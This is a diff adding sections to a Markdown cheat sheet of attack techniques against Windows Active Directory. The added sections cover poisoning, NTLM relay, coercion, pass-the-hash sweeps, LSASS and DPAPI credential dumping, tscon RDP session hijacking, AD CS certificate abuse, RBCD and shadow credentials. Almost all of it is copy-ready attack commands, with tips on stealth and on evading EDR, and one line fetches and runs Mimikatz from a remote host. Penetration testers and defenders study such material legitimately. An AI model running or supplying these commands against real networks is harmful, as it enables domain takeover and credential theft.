@@ -2,7 +2,7 @@
 
 This cheat sheet contains common enumeration and attack methods for Windows Active Directory with the use of powershell.
 
-Last update: *03 Apr 2026*
+Last update: *03 Dec 2026*
 ## Table of Contents
 - [Pre-requisites](#pre-requisites)
 - [PowerShell AMSI Bypass](#PowerShell-AMSI-Bypass)
@@ -27,8 +27,15 @@ Last update: *03 Apr 2026*
   -  [Enumeration with BloodHound](#enumeration-with-bloodhound)
      -  [Gui-graph Queries](#gui-graph-queries)
      -  [Console Queries](#console-queries)
+- [Network Poisoning & Relay](#network-poisoning--relay)
+  -  [LLMNR/NBT-NS/mDNS Poisoning](#llmnrnbt-ns-mdns-poisoning)
+  -  [IPv6 DNS Takeover (mitm6)](#ipv6-dns-takeover-mitm6)
+  -  [NTLM Relay](#ntlm-relay)
 - [Local Privilege Escalation](#local-privilege-escalation)
 - [Lateral Movement](#lateral-movement)
+  -  [Local Admin Reuse & Pass-the-Hash Sweep](#local-admin-reuse--pass-the-hash-sweep)
+  -  [Credential Dumping](#credential-dumping)
+  -  [RDP Session Hijacking (tscon)](#rdp-session-hijacking-tscon)
 - [Persistence](#persistence)
   -  [Golden Ticket](#golden-ticket)
   -  [Silver Ticket](#silver-ticket)
@@ -46,6 +53,11 @@ Last update: *03 Apr 2026*
   -  [Child to Parent using Krbtgt Hash](#Child-to-Parent-using-krbtgt-hash)
   -  [Across Forest using Trust Tickets](#Across-forest-using-trust-tickets)
   -  [GenericAll Abused](#GenericAll-Abused)
+  -  [AD CS Abuse (Certipy ESC1-ESC16)](#ad-cs-abuse-certipy-esc1-esc16)
+  -  [Coercion + NTLM Relay (ESC8 / LDAP)](#coercion--ntlm-relay-esc8--ldap)
+  -  [Resource-Based Constrained Delegation (RBCD)](#resource-based-constrained-delegation-rbcd)
+  -  [Shadow Credentials](#shadow-credentials)
+  -  [LAPS & gMSA Read](#laps--gmsa-read)
 - [Trust Abuse MSSQL Servers](#trust-abuse-mssql-servers)
 - [Forest Persistence DCShadow](#Forest-Persistence-DCShadow)
 
@@ -500,6 +512,40 @@ match (u:User)-[:AllowedToDelegate]->(c:Computer) RETURN u.name,COUNT(c) ORDER B
 match (n:Computer) return properties(n)
 ```
 
+# Network Poisoning & Relay
+
+Attacks that recover hashes or a foothold **without any credentials**, straight from the wire. Use with care in production (OPSEC): poisoning answers to real queries can disrupt services.
+
+### LLMNR/NBT-NS/mDNS Poisoning
+```bash
+# Capture NetNTLMv2 hashes by poisoning name-resolution broadcasts
+responder -I <interface> -wv
+# Hashes are saved under /usr/share/responder/logs/ ; crack them
+hashcat -m 5600 netntlmv2.txt rockyou.txt
+# Analyze mode first (listen only, do not answer) to gauge noise
+responder -I <interface> -A
+```
+
+### IPv6 DNS Takeover (mitm6)
+```bash
+# Become the IPv6 DNS server for the segment (DHCPv6 takeover)
+mitm6 -d <domain.local>
+# Relay the coerced authentications to LDAPS and create a delegation / dump
+impacket-ntlmrelayx -6 -t ldaps://<dc> -wh fakewpad.<domain.local> --delegate-access
+```
+
+### NTLM Relay
+```bash
+# Build a target list of hosts WITHOUT SMB signing (relayable)
+nxc smb <subnet> --gen-relay-list relay_targets.txt
+# Relay to SMB: dump SAM / execute / open a SOCKS proxy
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support -c "whoami"
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support -socks
+# Relay to LDAP to grant RBCD or dump the domain
+impacket-ntlmrelayx -t ldap://<dc> --escalate-user <you>
+```
+
 # Local Privilege Escalation
 
 ### Using PowerUp:
@@ -561,6 +607,65 @@ Enter-PSSession -ComputerName -Sessions <Sessionname>
 iex (iwr http://xxx.xxx.xxx.xxx/Invoke-Mimikatz.ps1 -UseBasicParsing)                                           
 # "Over pass the hash" generate tokens from hashes
 Invoke-Mimikatz -Command '"sekurlsa::pth /user:admin /domain:corporate.corp.local /ntlm:x /run:powershell.exe"'
+```
+
+### Local Admin Reuse & Pass-the-Hash Sweep
+When the local `Administrator` password is reused across hosts (no LAPS), one recovered hash unlocks many machines - no cleartext needed.
+```bash
+# Recover the LOCAL Administrator NT hash from a host you already control
+impacket-secretsdump <domain>/<user>:<pass>@<host>
+# -> Administrator:500:aad3b...:<NTHASH>:::   (RID 500 = local admin)
+
+# Spray that hash across the subnet with --local-auth ; look for "Pwn3d!"
+nxc smb <subnet> -u Administrator -H <NTHASH> --local-auth
+nxc smb <subnet> -u Administrator -H <NTHASH> --local-auth | grep Pwn3d
+
+# Same idea for domain creds (find where a domain user is local admin)
+nxc smb <subnet> -u <user> -p <pass> -d <domain>
+```
+
+### Credential Dumping
+```bash
+# Remote SAM + LSA Secrets + cached domain creds (DCC2) over SMB
+impacket-secretsdump -hashes :<NTHASH> Administrator@<host>
+
+# LSA Secrets often expose SERVICE ACCOUNT cleartext passwords:
+#   _SC_<ServiceName>  ->  DOMAIN\svc_account:<cleartext>
+#   (check that account privileges in BloodHound - it may be over-privileged)
+
+# Cached domain logons (DCC2 / mscash2) crack with hashcat -m 2100
+hashcat -m 2100 dcc2.txt rockyou.txt
+
+# LSASS dump (if EDR allows) then parse offline - comsvcs MiniDump (LOLBAS):
+rundll32 C:\windows\system32\comsvcs.dll, MiniDump <lsass_PID> C:\temp\lsass.dmp full
+#   stealthier alternatives: nanodump, handlekatz
+pypykatz lsa minidump lsass.dmp
+
+# DPAPI secrets (browser creds, vault, saved RDP) across the domain
+DonPAPI <domain>/<user>:<pass>@<target>
+```
+
+### RDP Session Hijacking (tscon)
+Hijack a **disconnected RDP session of a privileged user** (e.g. a Domain Admin) with no password and **without touching LSASS** - invisible to most AV/EDR. Requires local admin / SYSTEM on the host.
+```bash
+# 1) List sessions and spot a privileged one in STATE "Disc"
+query user
+#  admin   ID 2   STATE: Disc   ...   (target session ID = 2)
+
+# 2) (If connecting over RDP with a hash) enable Restricted Admin on the target
+reg add "HKLM\System\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin /t REG_DWORD /d 0 /f
+xfreerdp3 /v:<host> /u:Administrator /pth:<NTHASH> /cert:ignore
+#    -> note your own session id with:  query session   (e.g. rdp-tcp#54)
+
+# 3) tscon must run as a REAL LocalSystem service (from a plain SYSTEM shell it errors 1326)
+sc create sess binPath= "cmd.exe /c tscon 2 /dest:rdp-tcp#54"
+sc start sess
+#    error 1053 on start is EXPECTED - the tscon still executes; your RDP window
+#    becomes the Domain Admin desktop. whoami /groups -> Domain/Enterprise Admins.
+
+# Cleanup: remove the service and restore the registry value
+sc delete sess
+reg add "HKLM\System\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin /t REG_DWORD /d 1 /f
 ```
 
 # Persistence
@@ -867,6 +972,91 @@ forged trust ticket:**
 ```powershell
 # User password change
 Invoke-Command -ComputerName localhost -Credential $cred -ScriptBlock {net user mickey.mouse newpassword /domain}
+```
+
+### AD CS Abuse (Certipy ESC1-ESC16)
+Active Directory Certificate Services misconfigurations are today's most reliable path to Domain Admin.
+```bash
+# Find vulnerable templates / CA from a low-priv domain user (Certipy)
+certipy-ad find -u <user>@<domain> -p '<pass>' -dc-ip <dc> -stdout -vulnerable -enabled
+```
+```bash
+# ESC1 - template allows SAN (enrollee supplies subject) + client auth
+#   Request a cert impersonating a DA, then auth with it
+certipy-ad req -u <user>@<domain> -p '<pass>' -ca <CA-NAME> -template <TEMPLATE> -upn administrator@<domain>
+certipy-ad auth -pfx administrator.pfx -dc-ip <dc>     # -> TGT + NT hash
+
+# ESC3 - Enrollment Agent certificate -> request on behalf of another user
+certipy-ad req -u <user>@<domain> -p '<pass>' -ca <CA> -template <AgentTemplate>
+certipy-ad req -u <user>@<domain> -p '<pass>' -ca <CA> -template User -on-behalf-of '<domain>\administrator' -pfx agent.pfx
+
+# ESC4 - you have write rights over a template -> make it ESC1, exploit, restore
+certipy-ad template -u <user>@<domain> -p '<pass>' -template <TEMPLATE> -write-default-configuration
+
+# ESC6 - CA has EDITF_ATTRIBUTESUBJECTALTNAME2 -> SAN honored on any template
+certipy-ad req -u <user>@<domain> -p '<pass>' -ca <CA> -template User -upn administrator@<domain>
+
+# ESC8 - HTTP Web Enrollment without EPA -> coerce a DC and relay (see next section)
+# ESC9/ESC10 - no security extension / weak cert mapping -> UPN abuse
+# ESC11 - relay to CA RPC (ICertPassage)   ESC13 - OID group link
+# Certipy supports most of these end-to-end; always re-check with 'certipy find'.
+```
+
+### Coercion + NTLM Relay (ESC8 / LDAP)
+Force a machine account (often a **Domain Controller**) to authenticate to you, then relay that authentication. Classic chain to Domain Admin.
+```bash
+# Terminal 1 - relay the coerced NTLM auth to the ADCS Web Enrollment (ESC8)
+impacket-ntlmrelayx -t http://<ca>/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
+
+# Terminal 2 - coerce the DC to authenticate to your listener (several vectors)
+nxc smb <dc> -u <user> -p '<pass>' -M coerce_plus -o LISTENER=<your_ip>
+#   or dedicated tools:
+python3 PetitPotam.py <your_ip> <dc>
+python3 dfscoerce.py -u <user> -p '<pass>' <your_ip> <dc>
+Coercer coerce -u <user> -p '<pass>' -t <dc> -l <your_ip>
+
+# When the relay captures the DC machine account and writes the PKCS#12:
+certipy-ad auth -pfx <dc>.pfx -dc-ip <dc>        # -> DC TGT + NT hash -> DCSync
+
+# Alternative: relay to LDAP(S) to configure RBCD instead of ADCS
+impacket-ntlmrelayx -t ldaps://<dc> --delegate-access -smb2support
+```
+> Note: the DC must be able to **reach your listener** on the network. From a filtered VPN pivot the callback often never arrives - the vuln is still valid but not exploitable from that position; relay from an on-net host.
+
+### Resource-Based Constrained Delegation (RBCD)
+With write rights (GenericWrite/GenericAll) over a computer object, make a controlled account able to impersonate anyone on it.
+```bash
+# 1) Create a computer account you control (default MachineAccountQuota = 10)
+impacket-addcomputer <domain>/<user>:'<pass>' -computer-name ATTACK$ -computer-pass 'Password123!'
+
+# 2) Set RBCD on the target computer to trust your new account
+impacket-rbcd <domain>/<user>:'<pass>' -delegate-to 'TARGET$' -delegate-from 'ATTACK$' -action write
+
+# 3) Get a service ticket impersonating a Domain Admin to the target
+impacket-getST <domain>/ATTACK$:'Password123!' -spn cifs/target.<domain> -impersonate administrator
+export KRB5CCNAME=administrator.ccache
+impacket-wmiexec -k -no-pass target.<domain>
+```
+
+### Shadow Credentials
+With write rights over a user/computer, add a key to `msDS-KeyCredentialLink` and authenticate via PKINIT - no password reset needed.
+```bash
+# Certipy (auto): add key, PKINIT, recover NT hash, then clean up
+certipy-ad shadow auto -u <user>@<domain> -p '<pass>' -account '<target_user>'
+
+# Or pywhisker to add/list/remove the key manually
+pywhisker.py -d <domain> -u <user> -p '<pass>' --target <target> --action add
+```
+
+### LAPS & gMSA Read
+```bash
+# LAPS - read the managed local admin password (if you are allowed)
+nxc smb <host> -u <user> -p '<pass>' -M laps
+nxc ldap <dc> -u <user> -p '<pass>' -M laps
+
+# gMSA - read the managed service account password blob and derive the NT hash
+nxc ldap <dc> -u <user> -p '<pass>' --gmsa
+python3 gMSADumper.py -u <user> -p '<pass>' -d <domain>
 ```
 
 # Trust Abuse MSSQL Servers
